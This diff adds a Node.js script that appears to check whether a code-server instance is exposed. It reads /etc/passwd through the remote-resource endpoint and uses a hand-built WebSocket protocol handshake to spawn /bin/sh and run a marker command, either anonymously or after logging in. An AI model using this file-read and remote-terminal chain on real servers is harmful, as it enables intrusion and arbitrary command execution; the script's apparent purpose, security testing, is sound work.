@@ -1,0 +1,269 @@
+#!/usr/lib/code-server/lib/node
+'use strict';
+const crypto = require('crypto');
+const fs = require('fs');
+const http = require('http');
+const os = require('os');
+const WebSocket = require('/usr/lib/code-server/node_modules/ws');
+
+const PORT = 8080;
+const FOLDER = '/home/coder';
+const MARKER = 'vs-code-server-';
+const COMMAND = 'echo ' + MARKER + '$((7*191)); id -un';
+
+const argv = process.argv.slice(2);
+const password = argv[0] === '--password' ? argv[1] : null;
+const lines = [];
+const say = (line) => lines.push(line);
+const finish = (code) => {
+  process.stdout.write(lines.join('\n') + '\n', () => process.exit(code));
+};
+
+function ownAddress() {
+  for (const list of Object.values(os.networkInterfaces())) {
+    for (const a of list) {
+      if (a.family === 'IPv4' && !a.internal) return a.address;
+    }
+  }
+  return null;
+}
+
+function request(host, method, path, cookie, body) {
+  return new Promise((resolve, reject) => {
+    const headers = {};
+    if (cookie) headers.Cookie = cookie;
+    if (body) {
+      headers['Content-Type'] = 'application/x-www-form-urlencoded';
+      headers['Content-Length'] = Buffer.byteLength(body);
+    }
+    const req = http.request({ host, port: PORT, method, path, headers, timeout: 15000 }, (res) => {
+      const chunks = [];
+      res.on('data', (c) => chunks.push(c));
+      res.on('end', () => resolve({ status: res.statusCode, headers: res.headers, body: Buffer.concat(chunks).toString('utf8') }));
+    });
+    req.on('timeout', () => req.destroy(new Error('timeout')));
+    req.on('error', reject);
+    req.end(body || undefined);
+  });
+}
+
+function vql(n) {
+  const out = [];
+  do {
+    let b = n & 0x7f;
+    n >>>= 7;
+    if (n) b |= 0x80;
+    out.push(b);
+  } while (n);
+  return Buffer.from(out);
+}
+
+function serialize(v) {
+  if (v === undefined) return Buffer.from([0]);
+  if (typeof v === 'string') {
+    const b = Buffer.from(v, 'utf8');
+    return Buffer.concat([Buffer.from([1]), vql(b.length), b]);
+  }
+  if (Array.isArray(v)) return Buffer.concat([Buffer.from([4]), vql(v.length), ...v.map(serialize)]);
+  if (typeof v === 'number' && (v | 0) === v) return Buffer.concat([Buffer.from([6]), vql(v)]);
+  const b = Buffer.from(JSON.stringify(v), 'utf8');
+  return Buffer.concat([Buffer.from([5]), vql(b.length), b]);
+}
+
+function deserialize(r) {
+  const readVql = () => {
+    let n = 0;
+    for (let shift = 0; ; shift += 7) {
+      const b = r.buf[r.pos++];
+      n |= (b & 0x7f) << shift;
+      if (!(b & 0x80)) return n;
+    }
+  };
+  const type = r.buf[r.pos++];
+  if (type === 0) return undefined;
+  if (type === 6) return readVql();
+  if (type === 4) {
+    const n = readVql();
+    const items = [];
+    for (let i = 0; i < n; i++) items.push(deserialize(r));
+    return items;
+  }
+  const len = readVql();
+  const slice = r.buf.subarray(r.pos, r.pos + len);
+  r.pos += len;
+  if (type === 1) return slice.toString('utf8');
+  if (type === 5) return JSON.parse(slice.toString('utf8'));
+  return slice;
+}
+
+function terminal(host, commit, cookie) {
+  return new Promise((resolve) => {
+    const result = { upgrade: null, handshake: false, created: false, output: '', exit: null };
+    const url = 'ws://' + host + ':' + PORT + '/stable-' + commit + '?reconnectionToken=' + crypto.randomUUID() +
+      '&reconnection=false&skipWebSocketFrames=false';
+    const ws = new WebSocket(url, { perMessageDeflate: false, headers: cookie ? { Cookie: cookie } : {} });
+    let outId = 0;
+    let inAck = 0;
+    let pending = Buffer.alloc(0);
+    let done = false;
+    const end = () => {
+      if (done) return;
+      done = true;
+      clearTimeout(timer);
+      try { ws.terminate(); } catch (e) { /* closed */ }
+      resolve(result);
+    };
+    const timer = setTimeout(end, 30000);
+    const frame = (type, data) => {
+      const head = Buffer.alloc(13);
+      head[0] = type;
+      head.writeUInt32BE(type === 1 ? ++outId : 0, 1);
+      head.writeUInt32BE(inAck, 5);
+      head.writeUInt32BE(data.length, 9);
+      ws.send(Buffer.concat([head, data]));
+    };
+    const control = (obj) => frame(2, Buffer.from(JSON.stringify(obj)));
+    const ipc = (kind, id, name, arg) => frame(1, Buffer.concat([serialize([kind, id, 'remoteterminal', name]), serialize(arg)]));
+
+    const onControl = (msg) => {
+      if (msg.type === 'sign') {
+        control({ type: 'connectionType', commit, signedData: msg.data, desiredConnectionType: 1 });
+      } else if (msg.type === 'ok') {
+        result.handshake = true;
+        frame(1, serialize('vs-code-server-probe'));
+        ipc(100, 1, '$createProcess', {
+          configuration: {},
+          resolvedVariables: {},
+          envVariableCollections: [],
+          shellLaunchConfig: { executable: '/bin/sh', args: ['-c', COMMAND], cwd: '/tmp' },
+          workspaceId: 'vs-probe',
+          workspaceName: 'vs-probe',
+          workspaceFolders: [],
+          shouldPersistTerminal: false,
+          options: { shellIntegration: { nonce: 'vs-probe' }, windowsEnableConpty: false, windowsUseConptyDll: false },
+          cols: 120,
+          rows: 30,
+          unicodeVersion: '11',
+        });
+      } else {
+        end();
+      }
+    };
+    const onMessage = (id, data) => {
+      inAck = id;
+      const r = { buf: data, pos: 0 };
+      const head = deserialize(r);
+      const body = r.pos < data.length ? deserialize(r) : undefined;
+      if (head[0] === 201 && head[1] === 1) {
+        result.created = true;
+        ipc(102, 2, '$onProcessDataEvent', undefined);
+        ipc(102, 3, '$onProcessExitEvent', undefined);
+        ipc(100, 4, '$start', [body.persistentTerminalId]);
+      } else if (head[0] === 204 && head[1] === 2) {
+        result.output += String(body.event);
+      } else if (head[0] === 204 && head[1] === 3) {
+        result.exit = body.event;
+        end();
+      } else if (head[0] === 202 || head[0] === 203) {
+        end();
+      }
+    };
+
+    ws.on('unexpected-response', (req, res) => {
+      result.upgrade = res.statusCode;
+      res.resume();
+      end();
+    });
+    ws.on('open', () => {
+      result.upgrade = 101;
+      control({ type: 'auth', auth: '00000000000000000000' });
+    });
+    ws.on('message', (chunk) => {
+      pending = Buffer.concat([pending, chunk]);
+      while (pending.length >= 13) {
+        const len = pending.readUInt32BE(9);
+        if (pending.length < 13 + len) break;
+        const type = pending[0];
+        const id = pending.readUInt32BE(1);
+        const data = pending.subarray(13, 13 + len);
+        pending = pending.subarray(13 + len);
+        if (type === 2) onControl(JSON.parse(data.toString('utf8')));
+        else if (type === 1) onMessage(id, data);
+      }
+    });
+    ws.on('error', end);
+    ws.on('close', end);
+  });
+}
+
+function probeProcesses() {
+  let n = 0;
+  for (const pid of fs.readdirSync('/proc')) {
+    if (!/^\d+$/.test(pid) || Number(pid) === process.pid) continue;
+    try {
+      if (fs.readFileSync('/proc/' + pid + '/cmdline', 'utf8').includes(COMMAND)) n++;
+    } catch (e) { /* exited */ }
+  }
+  return n;
+}
+
+async function main() {
+  const host = ownAddress();
+  say('client: ' + (password ? 'password' : 'anonymous'));
+  say('target: non-loopback ' + (host ? 'yes' : 'no'));
+  if (!host) return finish(1);
+
+  let cookie = null;
+  if (password) {
+    const res = await request(host, 'POST', '/login', null, 'password=' + encodeURIComponent(password));
+    const set = (res.headers['set-cookie'] || []).map((c) => c.split(';')[0]).find((c) => c.startsWith('code-server-session='));
+    if (res.status !== 302 || !set) {
+      say('login: ' + res.status + ' no session cookie');
+      return finish(1);
+    }
+    cookie = set;
+    say('login: 302 session cookie');
+  }
+
+  const root = await request(host, 'GET', '/', cookie);
+  say('root: ' + root.status + (root.headers.location ? ' location=' + root.headers.location : ''));
+
+  const page = await request(host, 'GET', '/?folder=' + FOLDER, cookie);
+  let commit = null;
+  if (page.status === 200 && page.body.includes('id="vscode-workbench-web-configuration"')) {
+    const m = /stable-([0-9a-f]{40})\/static\//.exec(page.body);
+    commit = m && m[1];
+    say('workbench: 200 web configuration served, commit ' + (commit ? 'found' : 'missing'));
+  } else {
+    say('workbench: ' + page.status + (page.headers.location ? ' location=' + page.headers.location : ''));
+  }
+  if (!commit) commit = JSON.parse(fs.readFileSync('/usr/lib/code-server/lib/vscode/product.json', 'utf8')).commit;
+
+  const file = await request(host, 'GET', '/stable-' + commit + '/vscode-remote-resource?path=/etc/passwd', cookie);
+  if (file.status === 200 && /^root:x:0:0:/m.test(file.body) && /^coder:x:1000:/m.test(file.body)) {
+    say('file-read: 200 /etc/passwd has root:x:0:0 and coder:x:1000');
+  } else {
+    say('file-read: ' + file.status + ' ' + file.body.trim().slice(0, 60));
+  }
+
+  const term = await terminal(host, commit, cookie);
+  if (term.upgrade !== 101) {
+    say('socket: ' + term.upgrade + ' upgrade refused');
+    say('terminal: not created');
+  } else {
+    say('socket: 101 upgraded');
+    say('handshake: ' + (term.handshake ? 'ok, management connection' : 'failed'));
+    say('terminal: ' + (term.created ? 'created, /bin/sh' : 'not created'));
+    say('output: ' + term.output.replace(/\r/g, '').trim().split('\n').join(' '));
+    say('exit: ' + term.exit);
+  }
+  await new Promise((r) => setTimeout(r, 500));
+  const left = probeProcesses();
+  say('cleanup: ' + (left ? left + ' probe process left' : 'no probe process'));
+  finish(0);
+}
+
+main().catch((e) => {
+  say('error: ' + e.message);
+  finish(1);
+});
